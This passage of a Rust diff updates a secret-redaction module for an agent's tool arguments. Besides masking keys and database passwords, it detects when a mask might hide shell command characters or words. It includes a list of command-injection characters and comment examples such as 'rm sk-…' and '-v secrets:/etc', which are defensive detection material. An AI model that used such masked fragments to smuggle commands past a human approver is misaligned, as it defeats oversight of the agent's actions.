@@ -59,7 +59,9 @@
 //!
 //! The agent writes the text the masks are found in, so a mask ends where
 //! the secret ends: a separator, a line break or a `$(…)` ends a value of
-//! free text, and a private key ends with its last base64 line. What an
+//! free text, and a private key ends with its last base64 line. A header
+//! line of a key that holds an odd character stays readable, and the key
+//! after it goes all the same. What an
 //! approver reads also says how much is masked (`mcp_args_view`). A word
 //! after an escape written out (`\\n`, `\\r`, `\\t`) starts like any other.
 //!
@@ -235,11 +237,19 @@ thread_local! {
     static WORK: std::cell::Cell<u64> = const { std::cell::Cell::new(0) };
 }
 
+/// More than any text of these tests costs.
+#[cfg(test)]
+const MAX_WORK: u64 = 1 << 28;
+
 /// Count `n` bytes read (tests only).
 #[inline]
 fn charge(n: usize) {
     #[cfg(test)]
-    WORK.with(|w| w.set(w.get().saturating_add(n as u64 + 1)));
+    WORK.with(|w| {
+        w.set(w.get().saturating_add(n as u64 + 1));
+        // A reading that never ends fails its test, instead of hanging it.
+        assert!(w.get() < MAX_WORK, "a text is read without end");
+    });
     #[cfg(not(test))]
     let _ = n;
 }
@@ -247,35 +257,129 @@ fn charge(n: usize) {
 /// Return a deep-cloned Value with sensitive fields redacted.
 #[must_use]
 pub fn redact_sensitive_json(value: &Value) -> Value {
+    #[cfg(test)]
+    WORK.with(|w| w.set(0));
     redact_value(value, 0)
+}
+
+/// Characters that separate or start commands in a shell or a script. A
+/// backslash is one: `\u003b`, `\x3b` or `\073` is a `;` for whoever reads it.
+const COMMAND_CHARS: &[char] = &[
+    ' ', '\t', '\n', '\r', ';', '|', '&', '$', '`', '(', '<', '>', '\\',
+];
+
+thread_local! {
+    /// A mask written since [`redact_and_look`] began hides a command
+    /// character. Every place that writes a mask says what it hides
+    /// ([`hide`]): what a text holds before and after cannot tell, since the
+    /// agent writes what is around the mask, and some of it is encoded again.
+    static HIDES_COMMAND: std::cell::Cell<bool> = const { std::cell::Cell::new(false) };
+    /// A mask stands inside a text, or after an option of a list: whatever
+    /// rule put it there, the agent chose what is around it, and it may hide a
+    /// word of a command (`rm sk-…`, `-v secrets:/etc`).
+    static HIDES_WORD: std::cell::Cell<bool> = const { std::cell::Cell::new(false) };
+}
+
+/// What the masks of a value hide.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub struct Hidden {
+    /// A space, a line break or a command character.
+    pub command: bool,
+    /// What may be a word of a command: it is inside a text, or follows an
+    /// option.
+    pub word: bool,
+}
+
+/// A mask is written over `text`.
+fn hide(text: &str) {
+    charge(text.len());
+    if text.contains(COMMAND_CHARS) {
+        HIDES_COMMAND.set(true);
+    }
+}
+
+/// A mask is written over `value`: its texts and its keys.
+fn hide_value(value: &Value) {
+    match value {
+        Value::String(s) => hide(s),
+        Value::Array(items) => items.iter().for_each(hide_value),
+        Value::Object(members) => members.iter().for_each(|(k, v)| {
+            hide(k);
+            hide_value(v);
+        }),
+        _ => {}
+    }
+}
+
+/// [`redact_sensitive_json`], and what the masks hide.
+pub fn redact_and_look(value: &Value) -> (Value, Hidden) {
+    HIDES_COMMAND.set(false);
+    HIDES_WORD.set(false);
+    let masked = redact_sensitive_json(value);
+    let hidden = Hidden {
+        command: HIDES_COMMAND.get(),
+        word: HIDES_WORD.get(),
+    };
+    (masked, hidden)
 }
 
 fn redact_value(value: &Value, depth: usize) -> Value {
     if depth > MAX_DEPTH {
+        hide_value(value);
         return Value::String(REDACTED.to_string());
     }
     match value {
         Value::Object(map) => Value::Object(redact_object(map, depth)),
-        Value::Array(arr) => {
-            let mut before: Option<&Value> = None;
-            let mut out = Vec::with_capacity(arr.len());
-            for v in arr {
-                let flag = before.replace(v).and_then(Value::as_str);
-                let hidden = flag.is_some_and(|f| flag_hides(f, v.as_str(), v.is_number()));
-                out.push(if hidden {
-                    Value::String(REDACTED.to_string())
-                } else {
-                    redact_value(v, depth + 1)
-                });
-            }
-            Value::Array(out)
-        }
+        Value::Array(arr) => redact_list(arr, depth, false),
         Value::String(s) => Value::String(redact_text(s, depth)),
         other => other.clone(),
     }
 }
 
+/// A list of arguments; `client` when what is beside it runs a database client.
+fn redact_list(arr: &[Value], depth: usize, mut client: bool) -> Value {
+    let mut before: Option<&Value> = None;
+    let mut out = Vec::with_capacity(arr.len());
+    for v in arr {
+        let password = v.as_str().filter(|_| client).and_then(client_password);
+        client |= v.as_str().is_some_and(is_client);
+        let flag = before.replace(v).and_then(Value::as_str);
+        let hidden = flag.is_some_and(|f| flag_hides(f, v.as_str(), v.is_number()));
+        out.push(if hidden {
+            hide_value(v);
+            Value::String(REDACTED.to_string())
+        } else if let Some(password) = password {
+            Value::String(password)
+        } else {
+            redact_value(v, depth + 1)
+        });
+    }
+    Value::Array(out)
+}
+
+/// `value` is a database client, or a list that starts one.
+fn runs_client(value: &Value) -> bool {
+    match value {
+        Value::String(s) => is_client(s),
+        Value::Array(items) => items.iter().any(|v| v.as_str().is_some_and(is_client)),
+        _ => false,
+    }
+}
+
+/// The options of a database client given as one text (`-u root -p…`), read as
+/// on its command line. `None` for any other text.
+fn client_options(text: &str, depth: usize) -> Option<String> {
+    const CLIENT: &str = "mysql ";
+    if !text.trim_start().starts_with('-') {
+        return None;
+    }
+    let masked = redact_text(&format!("{CLIENT}{text}"), depth);
+    masked.strip_prefix(CLIENT).map(str::to_string)
+}
+
 fn redact_object(map: &Map<String, Value>, depth: usize) -> Map<String, Value> {
+    // `{"command": "mysql", "args": ["-p…"]}`: the program and its options.
+    let client = map.values().any(runs_client);
     // `{"name": "Authorization", "value": "Bearer …"}`: the value is the
     // secret the name names.
     let pair_secret = map.iter().any(|(k, v)| {
@@ -286,9 +390,18 @@ fn redact_object(map: &Map<String, Value>, depth: usize) -> Map<String, Value> {
     let mut next_suffix: HashMap<String, usize> = HashMap::new();
     for (k, v) in map {
         let value = if masks(k, v) || (pair_secret && k.eq_ignore_ascii_case("value")) {
+            hide_value(v);
             Value::String(REDACTED.to_string())
         } else {
-            redact_value(v, depth + 1)
+            match v {
+                Value::Array(items) if client && depth < MAX_DEPTH => {
+                    redact_list(items, depth + 1, true)
+                }
+                Value::String(s) if client && let Some(s) = client_options(s, depth + 1) => {
+                    Value::String(s)
+                }
+                _ => redact_value(v, depth + 1),
+            }
         };
         // A key can be a secret too (`{"ghp_…": 1}`).
         let key = redact_text(k, depth + 1);
@@ -330,11 +443,21 @@ fn unique_key(
 /// `flag` hides the one after it, a text or a number: a lone option whose
 /// name is sensitive, or `-u` before a `user:password`.
 fn flag_hides(flag: &str, next: Option<&str>, next_is_number: bool) -> bool {
+    let hides = flag_names_secret(flag, next, next_is_number);
+    if hides {
+        HIDES_WORD.set(true);
+    }
+    hides
+}
+
+fn flag_names_secret(flag: &str, next: Option<&str>, next_is_number: bool) -> bool {
     if next.is_none() && !next_is_number {
         return false;
     }
-    if USER_PASSWORD_FLAGS.contains(&flag) {
-        return next.is_some_and(|n| n.contains(':'));
+    if !flag.is_empty() && user_flag_len(flag) == flag.len() {
+        return next
+            .and_then(|n| n.split_once(':'))
+            .is_some_and(|(_, p)| !is_remote_path(flag, p.as_bytes()));
     }
     let Some(name) = flag.strip_prefix('-') else {
         return false;
@@ -446,29 +569,168 @@ fn is_too_deep(e: &serde_json::Error) -> bool {
     e.to_string().starts_with("recursion limit exceeded")
 }
 
+/// The mask of a text that cannot be read.
+fn all_hidden(s: &str) -> String {
+    hide(s);
+    REDACTED.to_string()
+}
+
 fn redact_text(s: &str, depth: usize) -> String {
     // A text that is itself a JSON document (a tool that answers with
     // its data serialised in `content[].text`) is masked by key too.
     // Untouched documents keep their exact bytes.
     let t = s.trim_start_matches(|c: char| c.is_whitespace() || c == '\u{feff}');
-    let mut loose = None;
+    let mut broken = false;
     if t.starts_with(['{', '[']) {
         charge(s.len());
         match serde_json::from_str::<Value>(s) {
             // Each value of the text is read where it stands, a key given
             // twice included, and only the masked spans are rewritten:
             // numbers, order, spacing and escapes elsewhere stay as sent.
-            Ok(_) => return redact_json_text(s, depth + 1).unwrap_or_else(|| REDACTED.to_string()),
+            Ok(_) => return redact_json_text(s, depth + 1).unwrap_or_else(|| all_hidden(s)),
             // Too deep to read: never kept unread.
-            Err(e) if is_too_deep(&e) => return REDACTED.to_string(),
+            Err(e) if is_too_deep(&e) => return all_hidden(s),
             // Refused (`NaN`, `1e400`, a trailing comma, a raw control
             // character, a BOM, a lone surrogate): read loosely, so a key
             // of any characters still hides its value.
-            Err(_) => loose = Some(redact_loose_json(s, depth + 1)),
+            Err(_) => broken = true,
         }
     }
-    let s = loose.as_deref().unwrap_or(s);
-    redact_query_values(&redact_url_userinfo(&redact_shapes(s)))
+    let loose = broken.then(|| redact_loose_json(s, depth + 1));
+    // `[ -f x ] && …` is read loosely too: a word it hides is one of a text.
+    if loose.as_deref().is_some_and(|l| l != s) {
+        HIDES_WORD.set(true);
+    }
+    redact_free_text(loose.as_deref().unwrap_or(s))
+}
+
+/// Levels of JSON in JSON read in a text that is no JSON document.
+const MAX_ESCAPE_LEVELS: usize = 3;
+
+/// The secrets of a text that is no JSON document. It is read as it was sent,
+/// then with the escapes of one more level read each time ([`unescaped`]):
+/// what any reading hides is masked, and what none hides keeps its bytes.
+fn redact_free_text(s: &str) -> String {
+    let mut spans = secret_spans(s);
+    let mut levels: Vec<Vec<Written>> = Vec::new();
+    let mut read = std::borrow::Cow::Borrowed(s);
+    while levels.len() < MAX_ESCAPE_LEVELS
+        && let Some((text, written)) = unescaped(&read)
+    {
+        levels.push(written);
+        spans.extend(secret_spans(&text).into_iter().map(|span| {
+            let back = |span, level: &Vec<Written>| sent(level, span);
+            levels.iter().rev().fold(span, back)
+        }));
+        read = text.into();
+    }
+    if !levels.is_empty() {
+        spans = joined(spans, true);
+    }
+    let masked = masked_at(s, &spans).0;
+    HIDES_WORD.set(HIDES_WORD.get() || masked != s);
+    masked
+}
+
+/// The bytes of the secrets of `s`, in order and apart: each rule reads the
+/// text the one before it masked.
+fn secret_spans(s: &str) -> Vec<(usize, usize)> {
+    let mut spans = shape_spans(s);
+    for rule in [userinfo_spans, query_spans, crate::redact_pairs::pair_spans] {
+        let (text, masks) = masked_at(s, &spans);
+        let more = rule(&text);
+        spans.extend(more.iter().map(|&span| sent(&masks, span)));
+        spans = joined(spans, false);
+    }
+    spans
+}
+
+/// `spans` in order, those that overlap made one; also those that only touch
+/// when `touching`.
+fn joined(mut spans: Vec<(usize, usize)>, touching: bool) -> Vec<(usize, usize)> {
+    spans.sort_unstable();
+    let mut out: Vec<(usize, usize)> = Vec::with_capacity(spans.len());
+    for (from, to) in spans {
+        match out.last_mut() {
+            Some(last) if from < last.1 || touching && from == last.1 => last.1 = last.1.max(to),
+            _ => out.push((from, to)),
+        }
+    }
+    out
+}
+
+/// The bytes of `span`, found in a text rewritten at `written`, in the text it
+/// was made from: a place inside a rewritten part is its start or its end.
+fn sent(written: &[Written], (from, to): (usize, usize)) -> (usize, usize) {
+    let place = |at: usize, end: bool| {
+        let k = written.partition_point(|w| w.plain.1 <= at);
+        match (
+            written.get(k),
+            k.checked_sub(1).and_then(|k| written.get(k)),
+        ) {
+            (Some(w), _) if w.plain.0 < at => {
+                if end {
+                    w.sent.1
+                } else {
+                    w.sent.0
+                }
+            }
+            (_, Some(w)) => w.sent.1 + (at - w.plain.1),
+            _ => at,
+        }
+    };
+    (place(from, false), place(to, true))
+}
+
+/// A part of a text that was rewritten (an escape read, a secret masked): its
+/// bytes in the new text and in the text as it was sent.
+struct Written {
+    plain: (usize, usize),
+    sent: (usize, usize),
+}
+
+/// `s` with the escapes a JSON string may hold read, one level of them, so
+/// that a text cut out of a JSON document is read as the text it says: a key or
+/// a password otherwise stops at the first `\/`, `\u002B` or `\"`. `None` when
+/// it holds none.
+fn unescaped(s: &str) -> Option<(String, Vec<Written>)> {
+    charge(s.len());
+    let mut out = String::new();
+    let mut all = Vec::new();
+    let mut copied = 0;
+    let mut i = 0;
+    while let Some(at) = s[i..].find('\\').map(|n| i + n) {
+        let mut rest = s[at + 1..].chars();
+        let c = match rest.next() {
+            Some(c @ ('"' | '\\' | '/')) => Some(c),
+            Some('n') => Some('\n'),
+            Some('r') => Some('\r'),
+            Some('t') => Some('\t'),
+            Some('u') => hex4(rest.as_str()).map(|unit| {
+                rest.nth(3);
+                decode_unit(unit, &mut rest)
+            }),
+            _ => None,
+        };
+        let Some(c) = c else {
+            i = at + 1;
+            continue;
+        };
+        i = s.len() - rest.as_str().len();
+        out.push_str(&s[copied..at]);
+        let from = out.len();
+        out.push(c);
+        copied = i;
+        all.push(Written {
+            plain: (from, out.len()),
+            sent: (at, i),
+        });
+    }
+    if all.is_empty() {
+        return None;
+    }
+    out.push_str(&s[copied..]);
+    Some((out, all))
 }
 
 /// A text that starts like JSON but that the parser refused, read
@@ -484,7 +746,7 @@ fn redact_text(s: &str, depth: usize) -> String {
 /// read the same way, its own quoted texts included.
 fn redact_loose_json(s: &str, depth: usize) -> String {
     let once = loose_pass(s, depth, false);
-    if once.contains("\\\"") {
+    if once.contains("\\\"") || once.contains("\\u0022") {
         loose_pass(&once, depth, true)
     } else {
         once
@@ -523,36 +785,23 @@ const EDIT_TEXT: u8 = 1;
 /// quote)`; `end` is `usize::MAX` while the block it opens is read.
 type PendingValue = (usize, usize, usize, Option<u8>);
 
-/// One loose reading of `s`. With `escaped`, `\"` reads as a quote and
-/// `\\` as a backslash (JSON quoted inside a JSON string).
+/// One loose reading of `s`. With `escaped`, its escapes are read first
+/// ([`unescaped`]): JSON quoted inside a JSON string.
 fn loose_pass(s: &str, depth: usize, escaped: bool) -> String {
     charge(s.len());
-    // The text read and, with `escaped`, the indices of the view where
-    // two bytes of `s` read as one: a view index maps back by the count
-    // of those before it. Only the escapes are stored.
-    let (view, folds): (std::borrow::Cow<'_, str>, Vec<usize>) = if escaped {
-        let (mut v, mut folds) = (String::with_capacity(s.len()), Vec::new());
-        let mut chars = s.chars().peekable();
-        while let Some(c) = chars.next() {
-            let c = match (c, chars.peek()) {
-                ('\\', Some(&n @ ('"' | '\\'))) => {
-                    chars.next();
-                    folds.push(v.len());
-                    n
-                }
-                _ => c,
-            };
-            v.push(c);
-        }
-        (v.into(), folds)
-    } else {
-        (s.into(), Vec::new())
+    // The text read, and which of its parts were written otherwise.
+    let (view, written): (std::borrow::Cow<'_, str>, Vec<Written>) = match unescaped(s) {
+        Some((view, written)) if escaped => (view.into(), written),
+        _ => (s.into(), Vec::new()),
     };
-    let raw = |i: usize| i + folds.partition_point(|&f| f < i);
-    let quote_mark = if escaped { "\\\"" } else { "\"" };
-    let mask_of = |quote: Option<u8>| match quote {
-        Some(b'"') => format!("{quote_mark}{REDACTED}{quote_mark}"),
-        Some(_) => format!("'{REDACTED}'"),
+    let raw = |i: usize| match written.partition_point(|w| w.plain.1 <= i) {
+        0 => i,
+        k => written[k - 1].sent.1 + (i - written[k - 1].plain.1),
+    };
+    // The quotes of a string stay as they were written.
+    let as_sent = |i: usize| &s[raw(i)..raw(i + 1)];
+    let mask_of = |start: usize, quote: Option<u8>| match quote {
+        Some(_) => format!("{0}{REDACTED}{0}", as_sent(start)),
         None => REDACTED.to_string(),
     };
     let v = view.as_bytes();
@@ -564,9 +813,29 @@ fn loose_pass(s: &str, depth: usize, escaped: bool) -> String {
     let mut comments = Comments::default();
     // Keys whose comments ended at one place, by that place.
     let mut commented: HashMap<usize, usize> = HashMap::new();
+    // By open block, the depth of the object its pairs belong to: its own,
+    // or that of the block around it when it was left open by a cut
+    // ([`json_block`]), since what closes it may as well close that one.
+    let mut owners: Vec<usize> = Vec::new();
+    // A single-quoted value after a comment: where, and past its end.
+    let mut quoted_value: Option<(usize, usize)> = None;
+    // Up to there a comment stands before a value: its brackets are no blocks.
+    let mut comment_end = 0;
+    // The end of the last bare `value` read.
+    let mut bare = 0;
     let mut i = 0;
     while i < v.len() {
+        // Passed whole, as without a comment: quotes and brackets inside it
+        // are its own.
+        if let Some((_, past)) = quoted_value.take_if(|(at, _)| i >= *at) {
+            i = i.max(past);
+            continue;
+        }
         match v[i] {
+            b'{' | b'[' | b'}' | b']' if i < comment_end => {
+                i += 1;
+                continue;
+            }
             b'{' | b'[' => {
                 let mut frame = if v[i] == b'{' { FRAME_OBJECT } else { 0 };
                 if pending
@@ -576,13 +845,15 @@ fn loose_pass(s: &str, depth: usize, escaped: bool) -> String {
                     frame |= FRAME_VALUE_BLOCK;
                 }
                 frames.push(frame);
+                owners.push(frames.len());
                 i += 1;
                 continue;
             }
             b'}' | b']' => {
                 close_frame(&mut frames, &mut pending, i + 1, |s, e, q| {
-                    edits.push((raw(s), raw(e), EDIT_MASK, mask_of(q)));
+                    edits.push((raw(s), raw(e.min(v.len())), EDIT_MASK, mask_of(s, q)));
                 });
+                owners.truncate(frames.len());
                 i += 1;
                 continue;
             }
@@ -619,22 +890,42 @@ fn loose_pass(s: &str, depth: usize, escaped: bool) -> String {
         if v.get(j) != Some(&b':') {
             if quote == b'"' {
                 // A value that holds quotes may be a JSON text of its own.
-                if body.contains("\\\"") {
+                // Its quotes may all be written as their code.
+                let coded = !body.contains("\\\"") && body.contains("\\u0022");
+                if coded || body.contains("\\\"") {
                     let text = decode_loose(body);
                     let nested = depth + LOOSE_STEP;
-                    let masked = if nested > MAX_DEPTH {
+                    let mut masked = if nested > MAX_DEPTH {
                         REDACTED.to_string()
                     } else {
                         redact_text(&text, nested)
                     };
+                    // Written again, it must read as it was sent: a `\x3b`
+                    // is no `x3b`, and a `\u0023` no `#`.
+                    let same = || {
+                        reads_the_same(body, coded)
+                            && (!escaped || reads_the_same(&s[raw(i + 1)..raw(close)], false))
+                    };
+                    if masked != text && (nested > MAX_DEPTH || !same()) {
+                        hide(body);
+                        masked = REDACTED.to_string();
+                    }
                     if masked != text {
                         let quoted =
                             serde_json::to_string(&masked).unwrap_or_else(|_| masked_json());
-                        let quoted = if escaped {
-                            quoted.replace('\\', "\\\\").replace('"', "\\\"")
-                        } else {
-                            quoted
-                        };
+                        let mut inner = quoted[1..quoted.len() - 1].to_string();
+                        if coded {
+                            inner = inner.replace("\\\"", "\\u0022");
+                        }
+                        if escaped {
+                            inner = inner.replace('\\', "\\\\");
+                        }
+                        // A quote reads the same with a backslash or without
+                        // one: written as the one that opens the string.
+                        if as_sent(i) != "\"" {
+                            inner = inner.replace('"', "\\\"");
+                        }
+                        let quoted = format!("{}{inner}{}", as_sent(i), as_sent(close));
                         edits.push((raw(i), raw(close + 1), EDIT_TEXT, quoted));
                     }
                 }
@@ -685,18 +976,28 @@ fn loose_pass(s: &str, depth: usize, escaped: bool) -> String {
                 i = j;
                 continue;
             };
+            comment_end = comment_end.max(at);
+            if at > j && v.get(at) == Some(&b'\'') {
+                let past = loose_string_close(v, at + 1, b'\'').map_or(at + 1, |c| c + 1);
+                quoted_value = Some((at, past));
+            }
             if at > j {
                 let keys = commented.entry(at).or_default();
                 *keys += 1;
                 if *keys > MAX_KEYS_PER_VALUE {
-                    let next = loose_value_span(v, at, "password").map_or(at, |span| span.2);
+                    let (next, open) = loose_value_span(v, at, "password")
+                        .map_or((at, 0), |span| (span.2, span.3));
+                    leave_open(&mut frames, &mut owners, open);
                     edits.push((raw(j), raw(next), EDIT_MASK, REDACTED.to_string()));
                     i = next;
                     continue;
                 }
             }
             if sensitive {
-                if let Some((start, end, next)) = loose_value_span(v, at, &key) {
+                if let Some((start, end, next, open)) = loose_value_span(v, at, &key) {
+                    // A block cut at a command (`{{ .p | quote }}`): what is
+                    // read next closes it, not the object around it.
+                    leave_open(&mut frames, &mut owners, open);
                     // Nothing reads the comment below: what it quotes may be
                     // a secret.
                     if v[j..at].iter().any(|c| matches!(c, b'"' | b'\'')) {
@@ -707,13 +1008,14 @@ fn loose_pass(s: &str, depth: usize, escaped: bool) -> String {
                     continue;
                 }
             } else if is_value {
-                if let Some(p) = loose_any_span(v, at) {
-                    pending.push((frames.len(), p.0, p.1, p.2));
+                if let Some(p) = loose_any_span(v, at, &mut bare) {
+                    pending.push((owners.last().copied().unwrap_or(0), p.0, p.1, p.2));
                 }
             } else if let Some(&q @ (b'"' | b'\'')) = v.get(at)
                 && let Some(end) = loose_string_close(v, at + 1, q)
                 && key_is_sensitive(&decode_loose(&view[at + 1..end]))
-                && let Some(frame) = frames.last_mut()
+                && let Some(&owner) = owners.last()
+                && let Some(frame) = frames.get_mut(owner.wrapping_sub(1))
             {
                 *frame |= FRAME_NAMED_SECRET;
             }
@@ -728,7 +1030,7 @@ fn loose_pass(s: &str, depth: usize, escaped: bool) -> String {
     // A text cut short: its open objects end with it.
     while !frames.is_empty() {
         close_frame(&mut frames, &mut pending, v.len(), |s, e, q| {
-            edits.push((raw(s), raw(e), EDIT_MASK, mask_of(q)));
+            edits.push((raw(s), raw(e.min(v.len())), EDIT_MASK, mask_of(s, q)));
         });
     }
     if edits.is_empty() {
@@ -739,15 +1041,23 @@ fn loose_pass(s: &str, depth: usize, escaped: bool) -> String {
     edits.sort_by(|a, b| a.0.cmp(&b.0).then(b.1.cmp(&a.1)).then(a.2.cmp(&b.2)));
     let mut out = String::with_capacity(s.len());
     let mut copied = 0;
-    for (start, end, _, text) in edits {
+    for (start, end, kind, text) in edits {
         if end <= copied {
             continue;
         }
         if start < copied {
             // A span that overlaps the last one written without nesting
             // in it: masked to its end.
+            hide(&s[copied..end]);
             out.push_str(REDACTED);
         } else {
+            if kind == EDIT_MASK {
+                // The quotes around a value are written again, not hidden.
+                let quote = text.split(REDACTED).next().unwrap_or_default();
+                let over = &s[start..end];
+                let over = over.strip_prefix(quote).unwrap_or(over);
+                hide(over.strip_suffix(quote).unwrap_or(over));
+            }
             out.push_str(&s[copied..start]);
             out.push_str(&text);
         }
@@ -755,6 +1065,13 @@ fn loose_pass(s: &str, depth: usize, escaped: bool) -> String {
     }
     out.push_str(&s[copied..]);
     out
+}
+
+/// The `open` blocks a cut value left open are now around what is read.
+fn leave_open(frames: &mut Vec<u8>, owners: &mut Vec<usize>, open: usize) {
+    let owner = owners.last().copied().unwrap_or(0);
+    frames.resize(frames.len() + open, 0);
+    owners.resize(frames.len(), owner);
 }
 
 /// Close the innermost open block at `end` (exclusive). The `value`s of
@@ -775,6 +1092,8 @@ fn close_frame(
     {
         pending.pop();
         if frame & FRAME_NAMED_SECRET != 0 {
+            // A value that starts past the close is still masked to its end.
+            let end = if start < end { end } else { usize::MAX };
             mask(start, value_end.min(end), quote);
         }
     }
@@ -874,13 +1193,14 @@ fn loose_string_close(v: &[u8], from: usize, quote: u8) -> Option<usize> {
 }
 
 /// The span to mask for the value at `j` of the sensitive `key`, and
-/// where reading resumes: `None` when there is nothing to mask.
-fn loose_value_span(v: &[u8], j: usize, key: &str) -> Option<(usize, usize, usize)> {
+/// where reading resumes, with how many blocks are open there: `None` when
+/// there is nothing to mask.
+fn loose_value_span(v: &[u8], j: usize, key: &str) -> Option<(usize, usize, usize, usize)> {
     match *v.get(j)? {
         q @ (b'"' | b'\'') => {
             let close = loose_string_close(v, j + 1, q);
             let end = close.unwrap_or(v.len());
-            (end > j + 1).then_some((j + 1, end, close.map_or(v.len(), |c| c + 1)))
+            (end > j + 1).then_some((j + 1, end, close.map_or(v.len(), |c| c + 1), 0))
         }
         b'{' | b'[' => {
             // Single-quoted strings are read too when its strings are.
@@ -892,9 +1212,12 @@ fn loose_value_span(v: &[u8], j: usize, key: &str) -> Option<(usize, usize, usiz
             } else {
                 Quote::Double
             };
-            let end = j + json_block_end(&v[j..], quote);
-            Some((j, end, end))
+            let (len, open) = json_block(&v[j..], quote);
+            Some((j, j + len, j + len, open))
         }
+        // The rule of keys reads it whole; masked here, its first line would
+        // go alone, and leave the key after it.
+        b'-' if v[j..].starts_with(KEY_BEGIN.as_bytes()) => None,
         _ => {
             let len = loose_scalar_len(v, j);
             let value = &v[j..j + len];
@@ -904,7 +1227,7 @@ fn loose_value_span(v: &[u8], j: usize, key: &str) -> Option<(usize, usize, usiz
                 && value
                     .iter()
                     .all(|c| c.is_ascii_digit() || b"-+.eE".contains(c));
-            (len > 0 && masks_by(key, is_number)).then_some((j, j + len, j + len))
+            (len > 0 && masks_by(key, is_number)).then_some((j, j + len, j + len, 0))
         }
     }
 }
@@ -912,7 +1235,10 @@ fn loose_value_span(v: &[u8], j: usize, key: &str) -> Option<(usize, usize, usiz
 /// The span of any value at `j` of a `value` key, with its quote: a
 /// string with its quotes, a block up to the end of the frame it opens
 /// (`usize::MAX` until then), a bare value up to its end.
-fn loose_any_span(v: &[u8], j: usize) -> Option<(usize, usize, Option<u8>)> {
+///
+/// `bare`: the end of the last bare value read. One that starts inside it
+/// ends there too, and is not read again: `{'value':a{'value':a…`.
+fn loose_any_span(v: &[u8], j: usize, bare: &mut usize) -> Option<(usize, usize, Option<u8>)> {
     match *v.get(j)? {
         q @ (b'"' | b'\'') => {
             let end = loose_string_close(v, j + 1, q).map_or(v.len(), |c| c + 1);
@@ -920,8 +1246,10 @@ fn loose_any_span(v: &[u8], j: usize) -> Option<(usize, usize, Option<u8>)> {
         }
         b'{' | b'[' => Some((j, usize::MAX, None)),
         _ => {
-            let len = loose_scalar_len(v, j);
-            (len > 0).then_some((j, j + len, None))
+            if j >= *bare {
+                *bare = j + loose_scalar_len(v, j);
+            }
+            (*bare > j).then_some((j, *bare, None))
         }
     }
 }
@@ -965,6 +1293,30 @@ fn decode_loose(body: &str) -> String {
         }
     }
     out
+}
+
+/// Whether every escape of a string's `body` is one of JSON that whoever
+/// reads the text decoded takes for the same thing: not one of a shell or a
+/// script, nor a quote, a `#` or a letter written as its code. `coded`: the
+/// quotes are written again as their code.
+fn reads_the_same(body: &str, coded: bool) -> bool {
+    let mut chars = body.chars();
+    while let Some(c) = chars.next() {
+        if c != '\\' {
+            continue;
+        }
+        let same = match chars.next() {
+            Some('u') => hex4(chars.as_str()).is_some_and(|unit| {
+                unit > 0x7F || [0x26, 0x3C, 0x3E].contains(&unit) || coded && unit == 0x22
+            }),
+            Some(c) => "\"\\/bfnrt".contains(c),
+            None => false,
+        };
+        if !same {
+            return false;
+        }
+    }
+    true
 }
 
 /// The UTF-16 code unit of the four hex digits that start `t`.
@@ -1030,6 +1382,9 @@ fn redact_json_text(s: &str, depth: usize) -> Option<String> {
     let mut out = String::with_capacity(s.len());
     let mut copied = 0;
     for (start, end, text) in edits {
+        if text == masked_json() {
+            hide(&s[start..end]);
+        }
         out.push_str(&s[copied..start]);
         out.push_str(&text);
         copied = end;
@@ -1163,6 +1518,20 @@ fn masked_json() -> String {
 /// [`redact_value`] over a span tree: the same rules, written as edits
 /// of the original text, in order.
 fn redact_spanned(v: &Spanned, depth: usize, edits: &mut Vec<(usize, usize, String)>) {
+    redact_beside(v, depth, false, edits);
+}
+
+/// [`runs_client`], for a value read with its place.
+fn spanned_runs_client(v: &Spanned) -> bool {
+    let is = |v: &Spanned| matches!(&v.node, Node::String(s) if is_client(s));
+    match &v.node {
+        Node::Array(items) => items.iter().any(is),
+        _ => is(v),
+    }
+}
+
+/// `v`, beside what runs a database client when `client`.
+fn redact_beside(v: &Spanned, depth: usize, client: bool, edits: &mut Vec<(usize, usize, String)>) {
     if depth > MAX_DEPTH {
         edits.push((v.start, v.end, masked_json()));
         return;
@@ -1173,6 +1542,7 @@ fn redact_spanned(v: &Spanned, depth: usize, edits: &mut Vec<(usize, usize, Stri
                 PAIR_NAME_FIELDS.contains(&normalize_key(k).as_str())
                     && matches!(&v.node, Node::String(s) if key_is_sensitive(s))
             });
+            let runs = members.iter().any(|(_, _, v)| spanned_runs_client(v));
             let input: std::collections::HashSet<&str> =
                 members.iter().map(|(k, _, _)| k.as_str()).collect();
             let mut out: std::collections::HashSet<String> = std::collections::HashSet::new();
@@ -1195,12 +1565,13 @@ fn redact_spanned(v: &Spanned, depth: usize, edits: &mut Vec<(usize, usize, Stri
                 if masks_by(k, is_number) || (pair_secret && k.eq_ignore_ascii_case("value")) {
                     edits.push((value.start, value.end, masked_json()));
                 } else {
-                    redact_spanned(value, depth + 1, edits);
+                    redact_beside(value, depth + 1, runs, edits);
                 }
             }
         }
         Node::Array(items) => {
             let mut before = None;
+            let mut client = client;
             for item in items {
                 let text = match &item.node {
                     Node::String(s) => Some(s.as_str()),
@@ -1209,14 +1580,18 @@ fn redact_spanned(v: &Spanned, depth: usize, edits: &mut Vec<(usize, usize, Stri
                 let is_number = matches!(item.node, Node::Number);
                 if before.is_some_and(|flag| flag_hides(flag, text, is_number)) {
                     edits.push((item.start, item.end, masked_json()));
+                } else if let Some(password) = text.filter(|_| client).and_then(client_password) {
+                    edits.push((item.start, item.end, format!("\"{password}\"")));
                 } else {
                     redact_spanned(item, depth + 1, edits);
                 }
+                client |= text.is_some_and(is_client);
                 before = text;
             }
         }
         Node::String(text) => {
-            let masked = redact_text(text, depth);
+            let options = client.then(|| client_options(text, depth)).flatten();
+            let masked = options.unwrap_or_else(|| redact_text(text, depth));
             if masked != *text {
                 let quoted = serde_json::to_string(&masked).unwrap_or_else(|_| masked_json());
                 edits.push((v.start, v.end, quoted));
@@ -1236,21 +1611,95 @@ struct Dead {
     /// Not a failure: the end of the database client's command line
     /// being read, on which `-p<password>` is a password.
     mysql_until: usize,
+    /// Not a failure either: the next `-----END ` (`usize::MAX`: none),
+    /// once it was looked for.
+    key_end: Option<usize>,
+    /// Up to there the lines of a private key are still masked: one of its
+    /// header lines was left readable.
+    key_until: usize,
+    /// Up to there the last word of a key is read again, by the other rules.
+    read_again: usize,
+    /// The next key after it (or the end of the text): it goes whole by
+    /// itself, and no rule reads it from here.
+    next_key: usize,
 }
 
-/// One pass over `s`: each credential shape becomes `***`.
-fn redact_shapes(s: &str) -> String {
+impl Dead {
+    /// `s[from..to]` was masked. When a private key began there and its
+    /// lines go on after one that was left readable, they are still to mask:
